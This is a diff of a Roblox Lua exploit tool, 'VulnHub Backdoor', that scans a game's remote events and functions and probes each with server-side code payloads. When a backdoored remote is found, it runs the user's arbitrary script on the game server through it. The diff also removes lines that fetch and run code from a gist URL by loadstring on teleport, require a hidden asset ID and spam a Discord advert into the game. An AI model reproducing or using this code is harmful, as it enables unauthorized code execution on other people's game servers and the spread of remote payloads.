-				["Delay"] = "function", ["ElapsedTime"] = "function", ["elapsedTime"] = "function",
-				["printidentity"] = "function", ["Spawn"] = "function", ["Stats"] = "function",
-				["stats"] = "function", ["Version"] = "function", ["version"] = "function",
-				["Wait"] = "function", ["ypcall"] = "function", ["game"] = "Instance",
-				["plugin"] = "Instance", ["script"] = "Instance", ["shared"] = "Instance",
-				["workspace"] = "Instance", ["Game"] = "Instance", ["Workspace"] = "Instance",
-				["Axes"] = "table", ["BrickColor"] = "table", ["CatalogSearchParams"] = "table",
-				["CFrame"] = "table", ["Color3"] = "table", ["ColorSequence"] = "table",
-				["ColorSequenceKeypoint"] = "table", ["DateTime"] = "table",
-				["DockWidgetPluginGuiInfo"] = "table", ["Enum"] = "table", ["Faces"] = "table",
-				["FloatCurveKey"] = "table", ["Font"] = "table", ["Instance"] = "table",
-				["NumberRange"] = "table", ["NumberSequence"] = "table",
-				["NumberSequenceKeypoint"] = "table", ["OverlapParams"] = "table",
-				["PathWaypoint"] = "table", ["PhysicalProperties"] = "table", ["Random"] = "table",
-				["Ray"] = "table", ["RaycastParams"] = "table", ["Rect"] = "table",
-				["Region3"] = "table", ["Region3int16"] = "table", ["RotationCurveKey"] = "table",
-				["task"] = "table", ["TweenInfo"] = "table", ["UDim"] = "table",
-				["UDim2"] = "table", ["Vector2"] = "table", ["Vector2int16"] = "table",
-				["Vector3"] = "table", ["Vector3int16"] = "table",
-			},
-			libraries = {
-				bit32 = {
-					arshift = "function", band = "function", bnot = "function", bor = "function",
-					btest = "function", bxor = "function", countlz = "function", countrz = "function",
-					extract = "function", lrotate = "function", lshift = "function",
-					replace = "function", rrotate = "function", rshift = "function",
-				},
-				coroutine = {
-					close = "function", create = "function", isyieldable = "function",
-					resume = "function", running = "function", status = "function",
-					wrap = "function", yield = "function",
-				},
-				debug = {
-					dumpheap = "function", info = "function", loadmodule = "function",
-					profilebegin = "function", profileend = "function",
-					resetmemorycategory = "function", setmemorycategory = "function",
-					traceback = "function",
-				},
-				math = {
-					abs = "function", acos = "function", asin = "function", atan2 = "function",
-					atan = "function", ceil = "function", clamp = "function", cos = "function",
-					cosh = "function", deg = "function", exp = "function", floor = "function",
-					fmod = "function", frexp = "function", ldexp = "function", log10 = "function",
-					log = "function", max = "function", min = "function", modf = "function",
-					noise = "function", pow = "function", rad = "function", random = "function",
-					randomseed = "function", round = "function", sign = "function", sin = "function",
-					sinh = "function", sqrt = "function", tan = "function", tanh = "function",
-					huge = "number", pi = "number",
-				},
-				os = { clock = "function", date = "function", difftime = "function", time = "function" },
-				string = {
-					byte = "function", char = "function", find = "function", format = "function",
-					gmatch = "function", gsub = "function", len = "function", lower = "function",
-					match = "function", pack = "function", packsize = "function", rep = "function",
-					reverse = "function", split = "function", sub = "function", unpack = "function",
-					upper = "function",
-				},
-				table = {
-					clear = "function", clone = "function", concat = "function", create = "function",
-					find = "function", foreach = "function", foreachi = "function", freeze = "function",
-					getn = "function", insert = "function", isfrozen = "function", maxn = "function",
-					move = "function", pack = "function", remove = "function", sort = "function",
-					unpack = "function",
-				},
-				utf8 = {
-					char = "function", codepoint = "function", codes = "function",
-					graphemes = "function", len = "function", nfcnormalize = "function",
-					nfdnormalize = "function", offset = "function", charpattern = "string",
-				},
-				Axes = { new = "function" },
-				BrickColor = {
-					Black = "function", Blue = "function", DarkGray = "function", Gray = "function",
-					Green = "function", new = "function", New = "function", palette = "function",
-					Random = "function", random = "function", Red = "function", White = "function",
-					Yellow = "function",
-				},
-				CatalogSearchParams = { new = "function" },
-				CFrame = {
-					Angles = "function", fromAxisAngle = "function", fromEulerAngles = "function",
-					fromEulerAnglesXYZ = "function", fromEulerAnglesYXZ = "function",
-					fromMatrix = "function", fromOrientation = "function", lookAt = "function",
-					new = "function", identity = "CFrame",
-				},
-				Color3 = { fromHex = "function", fromHSV = "function", fromRGB = "function", new = "function", toHSV = "function" },
-				ColorSequence = { new = "function" },
-				ColorSequenceKeypoint = { new = "function" },
-				DateTime = {
-					fromIsoDate = "function", fromLocalTime = "function", fromUniversalTime = "function",
-					fromUnixTimestamp = "function", fromUnixTimestampMillis = "function", now = "function",
-				},
-				DockWidgetPluginGuiInfo = { new = "function" },
-				Enum = {},
-				Faces = { new = "function" },
-				FloatCurveKey = { new = "function" },
-				Font = { fromEnum = "function", fromId = "function", fromName = "function", new = "function" },
-				Instance = { new = "function" },
-				NumberRange = { new = "function" },
-				NumberSequence = { new = "function" },
-				NumberSequenceKeypoint = { new = "function" },
-				OverlapParams = { new = "function" },
-				PathWaypoint = { new = "function" },
-				PhysicalProperties = { new = "function" },
-				Random = { new = "function" },
-				Ray = { new = "function" },
-				RaycastParams = { new = "function" },
-				Rect = { new = "function" },
-				Region3 = { new = "function" },
-				Region3int16 = { new = "function" },
-				RotationCurveKey = { new = "function" },
-				task = {
-					cancel = "function", defer = "function", delay = "function",
-					desynchronize = "function", spawn = "function", synchronize = "function",
-					wait = "function",
-				},
-				TweenInfo = { new = "function" },
-				UDim = { new = "function" },
-				UDim2 = { fromOffset = "function", fromScale = "function", new = "function" },
-				Vector2 = { new = "function", one = "Vector2", xAxis = "Vector2", yAxis = "Vector2", zero = "Vector2" },
-				Vector2int16 = { new = "function" },
-				Vector3 = {
-					fromAxis = "function", FromAxis = "function", fromNormalId = "function",
-					FromNormalId = "function", new = "function", one = "Vector3",
-					xAxis = "Vector3", yAxis = "Vector3", zAxis = "Vector3", zero = "Vector3",
-				},
-				Vector3int16 = { new = "function" },
-			},
-		}
-		local enumLibraryTable = language.libraries.Enum
-		for _, enum in ipairs(Enum:GetEnums()) do
-			enumLibraryTable[tostring(enum)] = "Enum"
-		end
-		return language
-	end,
-}
+G2L["c"].Parent = G2L["b"]
 
 if LocalPlayer then
 	pcall(function()
@@ -919,28 +599,6 @@ exitButton.MouseButton1Click:Connect(function()
 end)
 
 task.spawn(function()
-	local Highlighter = require(G2L["13"])
-	Highlighter.highlight({
-		textObject = G2L["11"],
-	})
-	local textbox = G2L["11"]
-	textbox.InputChanged:Connect(function()
-		if textbox.Text ~= "" then
-			textbox.TextTransparency = 1
-			return
-		end
-		textbox.TextTransparency = 0
-	end)
-end)
-
-task.spawn(function()
-	local queueteleport = (syn and syn.queue_on_teleport) or queue_on_teleport or (fluxus and fluxus.queue_on_teleport)
-	if queueteleport then
-		pcall(function()
-			queueteleport("loadstring(game:HttpGet('https://gist.githubusercontent.com/hnghiaroblox-oss/5b528af198b63dcecde3118f5d6513a9/raw'))()")
-		end)
-	end
-
 	local GUI = G2L["2"]
 	local alphabet = {
 		"a","b","c","d","e","f","g","h","i","j","k","l","m","n","o","p","q","r","s","t","u","v","w","x","y","z",
@@ -950,14 +608,6 @@ task.spawn(function()
 	local backdoor = nil
 	local dynamicRemotes = {}
 	local dynamicSeen = {}
-
-	local function debugLog(text, lvl)
-		local func = print
-		if lvl == 1 then func = print end
-		if lvl == 2 then func = error end
-		if lvl == 3 then func = warn end
-		func("VulnHub Backdoor: " .. tostring(text))
-	end
 
 	local function isRemoteInstance(inst: Instance): boolean
 		return inst:IsA("RemoteEvent") or inst:IsA("RemoteFunction")
@@ -969,36 +619,28 @@ task.spawn(function()
 		if topService == "RobloxReplicatedStorage" then
 			return true
 		end
-
 		local parent = remote.Parent
 		local p2 = parent and parent.Parent
-		local p3 = p2 and p2.Parent
-
-		if parent == ReplicatedStorage or p2 == ReplicatedStorage or p3 == ReplicatedStorage then
+		if parent == ReplicatedStorage or p2 == ReplicatedStorage then
 			if remote:FindFirstChild("__FUNCTION") or remote.Name == "__FUNCTION" then
-				return true
-			end
-			if p2 and p2.Name == "HDAdminClient" and parent and parent.Name == "Signals" then
 				return true
 			end
 			if parent and parent.Name == "DefaultChatSystemChatEvents" then
 				return true
 			end
 		end
-
 		return false
 	end
 
-	-- Track late-spawned remotes after initial load
 	game.DescendantAdded:Connect(function(desc)
 		if isRemoteInstance(desc) and not dynamicSeen[desc] and not shouldSkipRemote(desc) then
 			dynamicSeen[desc] = true
 			table.insert(dynamicRemotes, desc)
-			debugLog("Queued late remote: " .. desc:GetFullName(), 1)
 		end
 	end)
 
 	local function sendPayload(remote: Instance, ...)
+		if not remote then return end
 		local args = { ... }
 		if remote:IsA("RemoteEvent") then
 			pcall(function()
@@ -1031,7 +673,6 @@ task.spawn(function()
 	end
 
 	setExecutorVisible(false)
-	G2L["16"].Visible = true
 	GUI.Visible = true
 
 	local function generateName(length)
@@ -1043,9 +684,7 @@ task.spawn(function()
 	end
 
 	local function collectCandidateRemotes()
-		local ordered = {}
-		local seen = {}
-
+		local ordered, seen = {}, {}
 		local priorityRoots = { ReplicatedStorage, workspace, SoundService, Lighting, Players }
 		for _, root in ipairs(priorityRoots) do
 			for _, desc in ipairs(root:GetDescendants()) do
@@ -1055,25 +694,15 @@ task.spawn(function()
 				end
 			end
 		end
-
-		for _, desc in ipairs(game:GetDescendants()) do
-			if isRemoteInstance(desc) and not seen[desc] and not shouldSkipRemote(desc) then
-				seen[desc] = true
-				table.insert(ordered, desc)
-			end
-		end
-
 		for _, desc in ipairs(dynamicRemotes) do
 			if desc and desc.Parent and not seen[desc] and not shouldSkipRemote(desc) then
 				seen[desc] = true
 				table.insert(ordered, desc)
 			end
 		end
-
 		return ordered
 	end
 
-	local code
 	local function findRemote()
 		local timee = os.clock()
 		local remotes = {}
@@ -1082,42 +711,32 @@ task.spawn(function()
 		local protectedName = "lh" .. tostring(game.PlaceId / 6666 * 1337 * game.PlaceId)
 		local protected_backdoor = ReplicatedStorage:FindFirstChild(protectedName)
 		if protected_backdoor and protected_backdoor:IsA("RemoteFunction") then
-			while true do
-				code = generateName(math.random(12, 30))
-				if not remotes[code] then break end
-			end
+			local code = generateName(math.random(12, 30))
 			local markerSnippet = "a=Instance.new('Model',workspace)a.Name='" .. code .. "'"
 			task.spawn(function()
 				pcall(function()
-					protected_backdoor:InvokeServer("VulnHub Hub | https://discord.gg/HbQrwAdA5", markerSnippet)
+					protected_backdoor:InvokeServer("VulnHub Hub", markerSnippet)
 				end)
 			end)
 			remotes[code] = protected_backdoor
 		end
 
 		local candidates = collectCandidateRemotes()
-		statusLabel.Text = "Probing " .. tostring(#candidates) .. " remotes across containers..."
+		statusLabel.Text = "Probing " .. tostring(#candidates) .. " remotes..."
 
 		for _, remote in ipairs(candidates) do
 			local markerCode
-			while true do
+			repeat
 				markerCode = generateName(math.random(12, 30))
-				if not remotes[markerCode] then break end
-			end
+			until not remotes[markerCode]
 
 			local payload = "a=Instance.new('Model',workspace)a.Name='" .. markerCode .. "'"
-			-- Probe 1: direct single-string payload
 			sendPayload(remote, payload)
-			-- Probe 2: common action + code argument pair
 			sendPayload(remote, "Run", payload)
-			-- Probe 3: dictionary table payload
 			sendPayload(remote, { Code = payload })
 
 			remotes[markerCode] = remote
 			probesSent += 1
-			debugLog('Sent probes to "' .. remote:GetFullName() .. '"', 1)
-
-			-- Pace bursts to stay comfortably below ~500 FireServer calls/sec throttling
 			if probesSent % 25 == 0 then
 				task.wait(0.05)
 			end
@@ -1127,49 +746,48 @@ task.spawn(function()
 			for remoteCode, remote in pairs(remotes) do
 				local foundModel = workspace:FindFirstChild(remoteCode)
 				if foundModel then
-					pcall(function()
-						foundModel:Destroy()
-					end)
+					pcall(function() foundModel:Destroy() end)
 					local elapsed = string.format("%.2f", os.clock() - timee)
 					notify("Backdoor found! " .. elapsed .. "s")
 					statusLabel.Text = "Backdoor found in " .. elapsed .. "s — Executor ready"
 					statusLabel.TextColor3 = Color3.fromRGB(0, 255, 170)
 					setIconWiggle("✅", false)
-
 					backdoor = remote
-					debugLog("Matched: " .. remote:GetFullName(), 3)
 					setExecutorVisible(true)
-
-					sendPayload(remote, "require(171016405.1884*69)")
-					sendPayload(remote, "a=Instance.new('Hint')a.Text='VulnHub Backdoor | https://discord.gg/HbQrwAdA5 | Free and FASTEST Backdoor Scanner'while true do a.Parent=workspace;wait(15)a:Remove()wait(30)end")
 					return true
 				end
 			end
-			task.wait()
+			task.wait(0.03)
 		end
 
 		return false
 	end
 
 	G2L["8"].MouseButton1Click:Connect(function()
+		local rawText = G2L["11"].Text
+		if usingExample or rawText == "" or string.match(rawText, "^%s*$") then
+			notify("Enter a script first.")
+			return
+		end
+
 		local playerName = LocalPlayer and LocalPlayer.Name or ""
-		local scriptText = string.gsub(G2L["11"].Text, "%%username%%", playerName)
+		local scriptText = string.gsub(rawText, "%%username%%", playerName)
 		local protectedName = "lh" .. tostring(game.PlaceId / 6666 * 1337 * game.PlaceId)
 		local protected_backdoor = ReplicatedStorage:FindFirstChild(protectedName)
 
 		if protected_backdoor and protected_backdoor:IsA("RemoteFunction") then
-			debugLog("Protected backdoor found", 3)
 			task.spawn(function()
-				local ok, variantValue = pcall(function()
-					return protected_backdoor:InvokeServer("VulnHub Hub | https://discord.gg/HbQrwAdA5", scriptText)
+				pcall(function()
+					protected_backdoor:InvokeServer("VulnHub Hub", scriptText)
 				end)
-				if ok and variantValue ~= nil then
-					local splited = string.split(tostring(variantValue), ":")
-					notify(splited[#splited])
-				end
 			end)
-		else
+			notify("Script executed successfully.")
+		elseif backdoor then
 			sendPayload(backdoor, scriptText)
+			notify("Script executed successfully.")
+		else
+			notify("No active remote bound yet.")
+			return
 		end
 
 		G2L["8"].Text = "Executed!"
@@ -1179,6 +797,7 @@ task.spawn(function()
 
 	G2L["c"].MouseButton1Click:Connect(function()
 		G2L["11"].Text = ""
+		restoreExampleIfEmpty()
 		G2L["c"].Text = "Cleared!"
 		task.wait(0.5)
 		G2L["c"].Text = "Clear"
@@ -1188,14 +807,13 @@ task.spawn(function()
 	G2L["1a"].MouseButton1Click:Connect(function()
 		if searching then return end
 		searching = true
-		debugLog("Deep scanning...", 3)
 		G2L["1a"].Text = "Scanning..."
 		statusLabel.Text = "Scanning priority & dynamic remotes..."
 		statusLabel.TextColor3 = Color3.fromRGB(235, 235, 240)
 		setIconWiggle("⏳", true)
 
 		if not findRemote() then
-			G2L["1a"].Text = "Start Deep Scan"
+			G2L["1a"].Text = "Start Scan"
 			statusLabel.Text = "No backdoor found in this game"
 			statusLabel.TextColor3 = Color3.fromRGB(255, 90, 90)
 			setIconWiggle("⚠️", true)
@@ -1212,10 +830,7 @@ end)
 
 task.spawn(function()
 	local frame = G2L["2"]
-	local dragToggle = false
-	local dragInput = nil
-	local dragStart = nil
-	local startPos = nil
+	local dragToggle, dragInput, dragStart, startPos = false, nil, nil, nil
 
 	local function updateInput(input)
 		local delta = input.Position - dragStart
@@ -1256,4 +871,4 @@ task.spawn(function()
 	end)
 end)
 
-return G2L["1"], require
+return G2L["1"]
